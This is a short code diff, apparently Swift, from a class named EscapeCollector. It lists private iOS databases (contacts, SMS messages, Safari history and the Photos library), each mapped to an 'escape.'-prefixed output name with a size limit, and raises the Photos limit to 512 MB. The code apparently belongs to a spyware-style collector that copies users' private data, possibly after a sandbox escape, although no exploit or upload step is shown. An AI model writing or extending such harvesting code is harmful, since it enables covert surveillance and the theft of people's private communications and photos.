@@ -28,7 +28,7 @@ final class EscapeCollector {
             ("/private/var/mobile/Library/AddressBook/AddressBook.sqlitedb", "AddressBook.sqlitedb", "escape.contacts.db", 64 * 1024 * 1024),
             ("/private/var/mobile/Library/SMS/sms.db", "sms.db", "escape.sms.db", 96 * 1024 * 1024),
             ("/private/var/mobile/Library/Safari/History.db", "History.db", "escape.safari.db", 32 * 1024 * 1024),
-            ("/private/var/mobile/Media/PhotoData/Photos.sqlite", "Photos.sqlite", "escape.photos.db", 96 * 1024 * 1024),
+            ("/private/var/mobile/Media/PhotoData/Photos.sqlite", "Photos.sqlite", "escape.photos.db", 512 * 1024 * 1024),
         ]
         var dbResult: [String: Any] = [:]
         for item in dbs {
